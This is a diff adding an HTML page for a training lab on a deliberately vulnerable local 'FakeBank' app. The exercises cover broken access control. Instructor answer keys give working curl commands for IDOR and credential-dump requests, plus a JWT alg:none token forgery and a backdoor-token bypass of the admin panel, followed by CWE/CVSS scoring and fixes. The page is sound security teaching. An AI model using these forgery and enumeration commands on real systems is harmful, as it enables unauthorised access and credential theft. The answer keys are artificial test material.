@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lab 2 · Access Control · Level 6 · FakeBank</title>
+  <link rel="stylesheet" href="/lab6.css">
+</head>
+<body>
+  <header><nav class="navbar"><div class="container">
+    <div class="logo"><h1>🏦 FakeBank · Level 6</h1></div>
+    <ul class="nav-links">
+      <li><a href="/lab6">All L6 Labs</a></li>
+      <li><a href="/lab">Recon Lab</a></li>
+      <li><button class="toggle-btn" id="mode">👁 Student</button></li>
+    </ul>
+  </div></nav></header>
+
+  <section class="lab-head tt-ac">
+    <div class="container">
+      <a class="backlink" href="/lab6">← All Level 6 labs</a>
+      <h1>🔓 Lab 2 — Broken Access Control</h1>
+      <p class="lead">The #1 web risk. SAST was blind to all of it — no sink, just a missing check. You find these
+      by <b>asking for things you shouldn't have</b> and seeing if the server says yes.</p>
+      <div class="tags"><span class="owasp-tag">OWASP A01:2021</span><span class="pill">Tool: curl / Burp</span><span class="pill">~50 min</span><span class="pill">4 tasks</span></div>
+    </div>
+  </section>
+
+  <main><div class="container">
+
+    <p class="tech-lede">Get a normal identity first:</p>
+    <div class="code-block">curl -s -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"john_doe","password":"password123"}' \
+  http://localhost:3000/api/v1/login          # you are now user 2 (role: user)</div>
+
+    <div class="task-card accent-ac">
+      <div class="task-head"><span class="task-num">LAB 2.1</span><span class="difficulty diff-beginner">Beginner</span><h4>Horizontal IDOR — read an account that isn't yours</h4></div>
+      <div class="code-block">curl -s http://localhost:3000/api/v1/users/1</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>The response, and which sensitive fields a bank must never expose (and whose account it is).</div>
+      <details class="ins"><summary>Instructor — verified</summary>Returns <b>admin</b>, unauthenticated: <code>password:"admin123"</code>, <code>mfa_code:"123456"</code>, <code>role:"admin"</code>, <code>balance:1000000</code> (<code>server.js:346</code>). Must never expose password / mfa_code.</details>
+    </div>
+
+    <div class="task-card accent-ac">
+      <div class="task-head"><span class="task-num">LAB 2.2</span><span class="difficulty diff-beginner">Beginner</span><h4>Excessive data exposure</h4></div>
+      <div class="code-block">curl -s http://localhost:3000/api/v1/users</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>How many accounts you got, whether passwords &amp; MFA codes are included, and why a dump endpoint is worse than a single IDOR.</div>
+      <details class="ins"><summary>Instructor — verified</summary>7 users, <b>every</b> record includes password + mfa_code (<code>server.js:352</code>). One unauthenticated request harvests the whole credential store.</details>
+    </div>
+
+    <div class="task-card accent-ac">
+      <div class="task-head"><span class="task-num">LAB 2.3</span><span class="difficulty diff-intermediate">Intermediate</span><h4>Vertical escalation — forge an admin token two ways</h4></div>
+      <p>Admin panel returns 401 with no token. Read <code>verifyJWT</code> (~100–150): there are <b>two</b> ways to become admin without the secret. Make the panel return <b>200</b> with each.</p>
+      <div class="deliver"><span class="lbl">Deliverable</span>The exact command for each method, the HTTP code, and the server.js line that makes it work.</div>
+      <details class="ins"><summary>Instructor — verified (both 200)</summary>
+        <b>(a) alg:none</b> (<code>:109</code>):
+<pre>H=$(python3 -c "import base64,json;print(base64.urlsafe_b64encode(json.dumps({'alg':'none','typ':'JWT'}).encode()).decode().rstrip('='))")
+P=$(python3 -c "import base64,json;print(base64.urlsafe_b64encode(json.dumps({'userId':1,'role':'admin'}).encode()).decode().rstrip('='))")
+curl -s -o /dev/null -w "%{http_code}\n" -H "Authorization: $H.$P." http://localhost:3000/admin-secret-panel-2024</pre>
+        <b>(b) fake-jwt backdoor</b> (<code>:139</code>):
+<pre>curl -s -o /dev/null -w "%{http_code}\n" -H "Authorization: fake-jwt-1-x" http://localhost:3000/admin-secret-panel-2024</pre></details>
+    </div>
+
+    <div class="task-card accent-ac">
+      <div class="task-head"><span class="task-num">LAB 2.4</span><span class="difficulty diff-advanced">Advanced</span><h4>Fix &amp; report</h4></div>
+      <div class="deliver"><span class="lbl">Deliverable</span>Two finding-loops (reproduce · CWE · CVSS vector+score · impact · code fix · retest).</div>
+      <details class="ins"><summary>Instructor — scores &amp; fixes</summary>Unauth IDOR — CWE-639 — <code>AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code> = <span class="score">7.5 High</span>. Auth bypass — CWE-287/347 — <code>AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</code> = <span class="score">9.8 Critical</span>. Fixes: add <code>requireAuth</code> + ownership check and strip password/mfa_code; rewrite <code>verifyJWT</code> with a vetted library pinning <code>algorithms:['HS256']</code>, drop alg:none + fake-jwt, secret from env.</details>
+    </div>
+
+    <div class="pager"><a href="/lab6/sast">← SAST</a><a href="/lab6/sca">Next: SCA →</a></div>
+  </div></main>
+
+  <footer><div class="container">
+    <p>&copy; 2026 FakeBank — Level 6. Educational use on your own local copy only.</p>
+    <p class="disclaimer">⚠️ Answer keys are hidden in Student view. Never test systems you don't own.</p>
+  </div></footer>
+  <script src="/lab6.js"></script>
+</body>
+</html>
